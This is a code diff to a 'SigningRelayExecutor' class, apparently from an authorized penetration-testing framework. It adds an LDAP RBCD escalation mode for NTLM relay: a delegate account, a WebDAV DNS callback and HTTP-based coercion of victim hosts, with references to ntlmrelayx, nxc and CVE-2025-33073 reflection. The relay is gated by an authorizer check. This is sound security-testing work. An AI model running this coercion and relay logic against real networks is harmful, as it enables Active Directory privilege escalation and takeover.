@@ -67,6 +67,15 @@ class SigningRelayExecutor(ValidationExecutor):
                       rationale="Scope of the signing-posture / relay-exposure assessment.",
                       required=False),
             external_listener_spec(),
+            ParamSpec(name="delegate_from", kind="free", recommended="", required=False,
+                      description="Existing controlled account for LDAP escalation; required for escalate.",
+                      rationale="Avoids automatic account creation by ntlmrelayx."),
+            ParamSpec(name="callback_name", kind="free", recommended="", required=False,
+                      description="DNS name resolving to the HTTP listener; required for escalate.",
+                      rationale="WebDAV NTLM authentication requires a DNS callback name."),
+            ParamSpec(name="http_port", kind="free", recommended="80", required=False,
+                      description="Reachable WebDAV HTTP listener port for escalate.",
+                      rationale="Operator-selected HTTP transport port."),
             ParamSpec(name="coerce_victim", kind="free", recommended="", required=False,
                       description="Host to coerce; defaults to the selected exposed host.",
                       rationale="The coerced authentication feeds the operator's listener."),
@@ -94,8 +103,11 @@ class SigningRelayExecutor(ValidationExecutor):
             return [f"nxc smb/ldap on selected hosts; require {channel} exposure on {host}",
                     *external_relay_preview(
                         ctx, host, mode, v.get("coerce_victim") or host,
-                        v.get("external_listener") or "<ip>",
-                        action=action, shell_cmd=v.get("shell_cmd") or "")]
+                        (v.get("callback_name") or "<dns-name>") if mode == "ldap_rbcd"
+                        else (v.get("external_listener") or "<ip>"),
+                        action=action, shell_cmd=v.get("shell_cmd") or "",
+                        delegate_from=v.get("delegate_from") or "",
+                        http_port=int(v.get("http_port") or 80))]
         return ["nxc smb <host> -> SMB signing (required? else SMB relay / CVE-2025-33073 reflection)",
                 "nxc ldap <host> -> LDAP signing + channel binding (not required? -> LDAP relay)",
                 "classify per-host relay/reflection exposure (read-only; no coercion/relay fired)"]
@@ -209,6 +221,9 @@ class SigningRelayExecutor(ValidationExecutor):
             classification = "external_listener_required"
             predicate = ("Start ntlmrelayx on the operator listener as shown in steps_preview "
                          "and pass external_listener=<ip> to dispatch coercion")
+        elif mode == "ldap_rbcd" and (not v.get("delegate_from") or not v.get("callback_name")):
+            classification = "ldap_relay_prerequisites_required"
+            predicate = "Supply an existing delegate account and a DNS HTTP callback name"
         else:
             verdict = ctx.authorizer.authorize("relay", {"relay_target": host,
                                                         "mode": mode, "action": action})
@@ -219,7 +234,10 @@ class SigningRelayExecutor(ValidationExecutor):
                 artifact["gate"] = gate
                 return artifact
             dispatched_steps, classification = dispatch_external_coercion(
-                ctx, v.get("coerce_victim") or host, endpoint)
+                ctx, v.get("coerce_victim") or host,
+                v.get("callback_name") if mode == "ldap_rbcd" else endpoint,
+                auth_type="http" if mode == "ldap_rbcd" else "smb",
+                http_port=int(v.get("http_port") or 80))
             steps.extend(dispatched_steps)
             predicate = (external_dispatch_predicate(endpoint)
                          if classification == "coercion_dispatched_external"
